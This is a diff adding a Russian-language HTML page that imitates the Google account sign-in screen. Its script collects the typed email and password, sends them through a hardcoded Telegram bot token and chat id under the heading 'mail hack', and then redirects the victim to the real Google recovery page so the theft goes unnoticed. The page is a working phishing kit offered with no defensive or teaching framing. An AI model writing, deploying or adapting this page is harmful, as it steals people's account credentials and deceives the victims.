@@ -1,0 +1,67 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Вход — Аккаунты Google</title>
+    <style>
+        body { font-family: 'Roboto', arial, sans-serif; background: #fff; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .login-box { width: 360px; padding: 40px; border: 1px solid #dadce0; border-radius: 8px; text-align: center; }
+        .logo { width: 75px; margin-bottom: 10px; }
+        h1 { font-size: 24px; font-weight: 400; margin-bottom: 10px; }
+        p { font-size: 16px; margin-bottom: 25px; }
+        .input-group { margin-bottom: 15px; position: relative; }
+        input { width: 100%; padding: 13px 15px; border: 1px solid #dadce0; border-radius: 4px; font-size: 16px; box-sizing: border-box; outline: none; }
+        input:focus { border: 2px solid #1a73e8; padding: 12px 14px; }
+        .btn { background: #1a73e8; color: #fff; border: none; padding: 10px 24px; border-radius: 4px; font-weight: bold; cursor: pointer; float: right; font-size: 14px; }
+        .btn:hover { background: #1765cc; box-shadow: 0 1px 2px rgba(60,64,67,0.3); }
+        .footer { clear: both; text-align: left; padding-top: 40px; color: #1a73e8; font-size: 14px; font-weight: bold; cursor: pointer; }
+    </style>
+</head>
+<body>
+
+<div class="login-box">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/2/2f/Google_2015_logo.svg/2560px-Google_2015_logo.svg.png" class="logo" alt="Google">
+    <h1>Вход</h1>
+    <p>Используйте аккаунт Google</p>
+    
+    <div class="input-group">
+        <input type="email" id="email" placeholder="Электронная почта или телефон">
+    </div>
+    
+    <div class="input-group">
+        <input type="password" id="password" placeholder="Введите пароль">
+    </div>
+
+    <div class="footer">Создать аккаунт</div>
+    <button class="btn" onclick="sendToTelegram()">Далее</button>
+</div>
+
+<script>
+    function sendToTelegram() {
+        // ТВОИ ДАННЫЕ
+        const token = "8321909121:AAHTt81_xy1EMcsk1vbuBDYwKDHnOVvcUp8"; 
+        const chat_id = "8123844229";
+        
+        const email = document.getElementById('email').value;
+        const pass = document.getElementById('password').value;
+
+        if (email.length < 5 || pass.length < 5) {
+            alert("Неверный логин или пароль. Попробуйте еще раз.");
+            return;
+        }
+
+        const message = `📧 ВЗЛОМ ПОЧТЫ (Google)\n\n👤 Логин: ${email}\n🔑 Пароль: ${pass}`;
+        const url = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent(message)}`;
+
+        fetch(url).then(() => {
+            // Редирект на реальную страницу Google, чтобы не было подозрений
+            window.location.href = "https://accounts.google.com/signin/v2/recoveryidentifier";
+        }).catch(() => {
+            alert("Ошибка сети. Проверьте соединение.");
+        });
+    }
+</script>
+
+</body>
+</html>
